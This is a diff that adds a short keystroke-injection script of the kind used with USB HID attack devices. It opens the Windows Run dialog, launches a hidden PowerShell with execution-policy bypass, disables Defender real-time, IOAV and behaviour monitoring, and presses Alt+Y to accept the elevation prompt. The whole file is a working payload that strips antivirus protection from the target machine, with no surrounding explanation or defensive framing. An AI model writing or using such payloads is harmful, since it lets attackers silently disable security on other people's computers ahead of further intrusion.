@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Set-MpPreference -DisableRealtimeMonitoring
+STRING  $true;Set-MpPreference -DisableIOAVProtection $true;Set-MpPreference
+STRING  -DisableBehaviorMonitoring $true"
+ENTER
+DELAY 2500
+ALT y
